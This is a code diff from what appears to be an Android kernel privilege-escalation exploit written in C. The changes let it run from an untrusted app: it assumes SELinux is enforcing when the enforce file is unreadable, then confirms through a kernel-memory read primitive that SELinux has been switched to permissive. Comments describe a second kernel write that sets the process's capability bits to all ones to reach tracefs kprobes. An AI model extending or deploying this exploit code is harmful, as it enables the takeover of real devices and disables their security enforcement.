@@ -2305,9 +2305,15 @@ int main(int argc, char **argv)
         int se0 = read_selinux_enforce();
 
         if (se0 < 0) {
-            sb_log("VERIFY_FAIL selinux enforce unreadable\n");
-            for (;;)
-                pause();
+            if (kread_app_mode_active()) {
+                sb_log("[*] app: /sys/fs/selinux/enforce unreadable under "
+                       "untrusted_app; assuming enforcing=1 for write #1\n");
+                se0 = 1;
+            } else {
+                sb_log("VERIFY_FAIL selinux enforce unreadable\n");
+                for (;;)
+                    pause();
+            }
         }
         if (se0 == 0) {
             sb_log("[*] selinux already permissive; write #1 skipped\n");
@@ -2321,12 +2327,22 @@ int main(int argc, char **argv)
                 pause();
         }
     }
-    if (read_selinux_enforce() != 0) {
-        sb_log("VERIFY_FAIL selinux not permissive\n");
-        for (;;)
-            pause();
+    {
+        int se1 = read_selinux_enforce();
+
+        if (se1 != 0) {
+            if (se1 < 0 && kread_app_mode_active()) {
+                sb_log("[*] app: selinux enforce still unreadable after write "
+                       "#1; verification deferred to kread\n");
+            } else {
+                sb_log("VERIFY_FAIL selinux not permissive\n");
+                for (;;)
+                    pause();
+            }
+        } else {
+            sb_log("[+] write ok: SELinux permissive\n");
+        }
     }
-    sb_log("[+] write ok: SELinux permissive\n");
 
     /* Write #2: cap_effective.lo -> 0xffffffff.  SELinux is permissive now;
      * the low 32 capability bits unlock tracefs kprobe events, giving an
@@ -2368,6 +2384,19 @@ int main(int argc, char **argv)
             sb_log("VERIFY_FAIL kread smoke val=%#" PRIx64 "\n", val);
             for (;;)
                 pause();
+        }
+        if (kread_app_mode_active()) {
+            uint64_t tse = g_prof.sym_selinux_state + slide +
+                           g_prof.selinux_enforcing_off;
+            uint64_t sev = 0;
+
+            if (kread_addrs(&tse, 1, &sev) != 0 || (sev & 0xffU) != 0) {
+                sb_log("VERIFY_FAIL app selinux_state.enforcing=%#" PRIx64
+                       "\n", sev & 0xffU);
+                for (;;)
+                    pause();
+            }
+            sb_log("[+] app: selinux_state.enforcing verified 0 via kread\n");
         }
         g_sb_prepurge = stageb_verify_reclaim;
         sb_log("[+] kread ready; pre-purge reclaim verification armed\n");
